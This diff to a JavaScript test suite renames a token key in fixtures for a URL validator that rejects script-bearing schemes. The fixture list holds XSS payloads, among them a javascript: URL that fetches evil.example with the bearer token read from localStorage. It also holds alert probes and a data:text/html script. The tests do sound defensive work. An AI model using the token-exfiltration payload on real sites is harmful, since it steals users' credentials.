@@ -46,7 +46,7 @@ describe('validateFeedUrl — rejects script-bearing schemes', () => {
   // — which holds the API bearer token in localStorage.
   const dangerous = [
     'javascript:alert(document.domain)',
-    "javascript:fetch('https://evil.example/'+localStorage.getItem('tradew_token'))",
+    "javascript:fetch('https://evil.example/'+localStorage.getItem('startova_token'))",
     'JavaScript:alert(1)',
     '  javascript:alert(1)  ',
     'data:text/html,<script>alert(1)</script>',
